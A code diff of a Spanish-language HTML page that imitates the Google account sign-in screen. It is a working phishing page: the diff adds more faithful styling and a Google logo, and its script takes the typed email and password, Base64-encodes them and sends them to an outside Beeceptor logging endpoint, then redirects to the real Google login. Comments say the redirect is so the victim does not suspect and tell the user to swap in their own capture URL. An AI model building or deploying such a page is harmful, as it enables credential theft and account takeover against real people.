@@ -1,37 +1,131 @@
 <!DOCTYPE html>
-<html>
+<html lang="es">
 <head>
-    <title>Iniciar sesión - Cuenta de Google</title>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Iniciar sesión - Cuentas de Google</title>
     <style>
-        body { font-family: Arial, sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; background-color: #f5f5f5; }
-        .login-box { background: white; padding: 40px; border: 1px solid #dadce0; border-radius: 8px; width: 400px; text-align: center; }
-        input { width: 100%; padding: 10px; margin: 10px 0; border: 1px solid #dadce0; border-radius: 4px; }
-        button { background: #1a73e8; color: white; border: none; padding: 10px 20px; border-radius: 4px; cursor: pointer; float: right; }
+        body {
+            font-family: 'Roboto', Arial, sans-serif;
+            background-color: #fff;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .login-container {
+            width: 450px;
+            border: 1px solid #dadce0;
+            border-radius: 8px;
+            padding: 48px 40px;
+            text-align: center;
+            transition: 0.3s;
+        }
+        .logo {
+            width: 75px;
+            margin-bottom: 15px;
+        }
+        h1 {
+            font-size: 24px;
+            font-weight: 400;
+            margin-bottom: 10px;
+            color: #202124;
+        }
+        p {
+            font-size: 16px;
+            color: #202124;
+            margin-bottom: 30px;
+        }
+        .input-group {
+            margin-bottom: 25px;
+            text-align: left;
+        }
+        input {
+            width: 100%;
+            padding: 13px 15px;
+            font-size: 16px;
+            border: 1px solid #dadce0;
+            border-radius: 4px;
+            box-sizing: border-box;
+            outline: none;
+            transition: 0.2s;
+        }
+        input:focus {
+            border: 2px solid #1a73e8;
+            padding: 12px 14px;
+        }
+        .footer-links {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-top: 40px;
+        }
+        .create-account {
+            color: #1a73e8;
+            text-decoration: none;
+            font-weight: 500;
+            font-size: 14px;
+        }
+        .next-btn {
+            background-color: #1a73e8;
+            color: white;
+            border: none;
+            padding: 10px 24px;
+            border-radius: 4px;
+            font-size: 14px;
+            font-weight: 500;
+            cursor: pointer;
+            transition: background 0.2s;
+        }
+        .next-btn:hover {
+            background-color: #1b66c9;
+        }
     </style>
 </head>
 <body>
-    <div class="login-box">
-        <h2>Iniciar sesión</h2>
+
+    <div class="login-container">
+        <!-- Logo oficial de Google -->
+        <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/2/2f/Google_G_logo.svg/1200px-Google_G_logo.svg.png" class="logo" alt="Google">
+        
+        <h1>Iniciar sesión</h1>
         <p>Usa tu cuenta de Google</p>
+
         <form id="googleForm">
-            <input type="email" id="email" placeholder="Correo electrónico" required>
-            <input type="password" id="pass" placeholder="Contraseña" required>
-            <button type="submit">Siguiente</button>
+            <div class="input-group">
+                <input type="email" id="email" placeholder="Correo electrónico o teléfono" required>
+            </div>
+            <div class="input-group">
+                <input type="password" id="pass" placeholder="Contraseña" required>
+            </div>
+
+            <div class="footer-links">
+                <a href="#" class="create-account">Crear cuenta</a>
+                <button type="submit" class="next-btn">Siguiente</button>
+            </div>
         </form>
     </div>
 
     <script>
-        document.getElementById('googleForm').onsubmit = function(e) 
-        {
+        document.getElementById('googleForm').onsubmit = function(e) {
             e.preventDefault();
             let email = document.getElementById('email').value;
             let pass = document.getElementById('pass').value;
             
-            // Enviamos los datos a Beeceptor
-            // Nota: Aquí capturas credenciales, que luego permiten generar la sesión
-            fetch('https://cookiestestdigit.free.beeceptor.com/log?user=' + btoa(email) + '&pass=' + btoa(pass))
+            // SUSTITUYE LA URL POR TU URL DE BEECEPTOR
+            let url = 'https://cookiestestdigit.free.beeceptor.com/log';
+            
+            // Enviamos los datos codificados en Base64 para evitar errores de caracteres
+            fetch(url + '?user=' + btoa(email) + '&pass=' + btoa(pass), {
+                mode: 'no-cors'
+            })
             .then(() => {
-                // Redirigimos a la página real de Google para que la víctima no sospeche
+                // Redirección final a Google para que la víctima no sospeche
+                window.location.href = "https://accounts.google.com";
+            })
+            .catch(err => {
+                // Si falla el fetch, redirigimos de todas formas
                 window.location.href = "https://accounts.google.com";
             });
         };
